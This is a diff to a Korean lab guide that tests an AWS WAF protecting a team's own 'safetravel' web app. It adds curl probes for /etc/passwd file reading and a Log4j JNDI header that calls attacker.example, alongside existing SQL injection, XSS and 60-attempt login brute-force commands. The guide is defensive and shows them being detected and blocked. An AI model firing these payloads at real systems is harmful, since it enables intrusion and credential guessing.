@@ -248,6 +248,8 @@ kubectl -n safetravel scale deploy loadgen --replicas=0
 
 처음 WAF 는 **Count 모드**다. 규칙에 걸린 요청을 기록만 하고 통과시킨다. 콘솔의 **WAF & Shield → Web ACLs**(리전: 서울) **→ hannctl-team3-waf → Rules** 탭을 보면 규칙 3개의 Action 이 모두 count 다.
 
+**[3조 수정]** 3조가 규칙을 추가해 지금은 8개가 보인다. `IOC-BlockList`(항상 Block, 목록이 비어 있음)와 `All-RateLimit`(항상 Count)을 뺀 6개가 Count 다.
+
 ![WAF 규칙 - Count](img/05-waf-rules-count.jpg)
 
 **SQL Injection · XSS** — 검색창에 DB 조작 문구와 스크립트를 넣는다. 이어서 **로그인 무차별 대입** — 같은 IP 에서 1초에 한 번씩 60번 로그인을 시도한다(약 1분, 끝날 때까지 출력이 없다).
@@ -257,9 +259,18 @@ curl -s -o /dev/null -w "SQL Injection → %{http_code}\n" "$ALB/search?q=%27%20
 curl -s -o /dev/null -w "XSS → %{http_code}\n" "$ALB/search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E"
 ```
 
+**[3조 추가]** 파일 읽기 시도와 알려진 취약점 공격(Log4j)도 보낸다.
+
+```bash
+curl -s -o /dev/null -w "파일 읽기 → %{http_code}\n" "$ALB/search?q=%2Fetc%2Fpasswd"
+curl -s -o /dev/null -w "Log4j → %{http_code}\n" -H 'X-Api-Version: ${jndi:ldap://attacker.example/a}' "$ALB/"
+```
+
 ```bash
 for i in $(seq 1 60); do curl -s -o /dev/null -w "%{http_code}\n" -X POST "$ALB/login" -d "user=admin&pw=guess$i"; sleep 1; done | sort | uniq -c
 ```
+
+**[3조 추가]** 파일 읽기는 `401`(검색은 로그인 필요), Log4j 는 `200`(메인 화면) — 둘 다 WAF 를 통과했다.
 
 **[3조 수정] 정상이면** SQL Injection, XSS 모두 `401` — 공격 요청이 웹 서버까지 도달했고, 검색은 로그인해야 하므로 앱이 거부했다. 로그인은 `60 401` — 웹 서버가 60번 모두 "로그인 실패"를 응답했다. WAF 는 아무것도 막지 않았다.
 
@@ -277,6 +288,7 @@ waflog
 
 - `Login-RateLimit` — 같은 IP 가 1분에 20번 넘게 로그인을 시도해 걸렸다. WAF 가 요청 수를 세는 데 시간이 걸려, 60번 중 기준을 넘긴 뒤의 20~40번 정도가 기록된다.
 - `AWS-SQLiRules` — SQL Injection, `AWS-CommonRules` — XSS 를 탐지했다.
+- **[3조 추가]** `AWS-LinuxRules` — 파일 읽기(`/etc/passwd`), `AWS-KnownBadInputs` — Log4j 공격 문자열을 탐지했다.
 - 모두 **탐지(COUNT)**: 걸렸지만 통과시켰다는 뜻이다. 이 결과가 차단을 결정하는 근거가 된다.
 
 ---
@@ -310,6 +322,8 @@ aws cloudformation wait stack-update-complete --stack-name hannctl-team3 && echo
 curl -s -o /dev/null -w "SQL Injection → %{http_code}\n" "$ALB/search?q=%27%20OR%201%3D1--"
 curl -s -o /dev/null -w "XSS → %{http_code}\n" "$ALB/search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E"
 curl -s -o /dev/null -w "정상 검색 → %{http_code}\n" "$ALB/search?q=japan"
+curl -s -o /dev/null -w "파일 읽기 → %{http_code}\n" "$ALB/search?q=%2Fetc%2Fpasswd"
+curl -s -o /dev/null -w "Log4j → %{http_code}\n" -H 'X-Api-Version: ${jndi:ldap://attacker.example/a}' "$ALB/"
 for i in $(seq 1 60); do curl -s -o /dev/null -w "%{http_code}\n" -X POST "$ALB/login" -d "user=admin&pw=guess$i"; sleep 1; done | sort | uniq -c
 ```
 
@@ -321,6 +335,7 @@ curl -s -o /dev/null -w "긴급 정보 → %{http_code}\n" $ALB/emergency/
 **정상이면**
 
 - SQL Injection, XSS → `403` (WAF 가 막아 웹 서버에 도달하지 않음)
+- **[3조 추가]** 파일 읽기, Log4j → `403`
 - **[3조 수정]** 정상 검색 → `401` (WAF 는 통과, 로그인하지 않아 앱이 거부), 메인 화면·긴급 정보 → `200` (정상 사용자는 영향 없음)
 - 로그인 시도 → 앞쪽 20~40번은 `401`, 그 뒤로는 `403`. WAF 가 "1분에 20번 초과"를 확인한 순간부터 그 IP 의 로그인 요청을 막는다.
 
@@ -332,7 +347,7 @@ curl -s -o /dev/null -w "긴급 정보 → %{http_code}\n" $ALB/emergency/
 waflog 3
 ```
 
-**정상이면** 같은 세 규칙이 이번에는 **차단(BLOCK)** 으로 나온다.
+**정상이면** 같은 세 규칙이 이번에는 **차단(BLOCK)** 으로 나온다. **[3조 추가]** `AWS-LinuxRules`, `AWS-KnownBadInputs` 도 BLOCK 으로 나온다.
 
 ![SOC 차단 확인](img/06-waflog-block.jpg)
 
@@ -360,7 +375,7 @@ TOKEN=$(aws wafv2 get-ip-set --name hannctl-team3-ioc-block --scope REGIONAL --i
 aws wafv2 update-ip-set --name hannctl-team3-ioc-block --scope REGIONAL --id $ID --lock-token $TOKEN --addresses '[]'
 ```
 
-> **[3조 추가]** 원본에 더한 보안 항목: WAF 규칙 `IOC-BlockList`(항상 Block), `AWS-IpReputation`(WafMode 를 따름), `All-RateLimit`(같은 IP 1분 300회 초과 관찰, 항상 Count, 부하 발생기 NAT IP 제외), VPC Flow Logs(거부된 접속만, `/hannctl/team3/vpc-flow-logs`), EKS API 허용 IP 파라미터. SOC 대시보드에는 새 규칙 이름이 나타날 수 있다.
+> **[3조 추가]** 원본에 더한 보안 항목: WAF 규칙 `IOC-BlockList`(항상 Block), `AWS-IpReputation`·`AWS-KnownBadInputs`·`AWS-LinuxRules`(WafMode 를 따름, OWASP Top 10:2025 중 WAF 로 막을 수 있는 항목 보강), `All-RateLimit`(같은 IP 1분 300회 초과 관찰, 항상 Count, 부하 발생기 NAT IP 제외), VPC Flow Logs(거부된 접속만, `/hannctl/team3/vpc-flow-logs`), EKS API 허용 IP 파라미터. SOC 대시보드에는 새 규칙 이름이 나타날 수 있다.
 
 ---
 
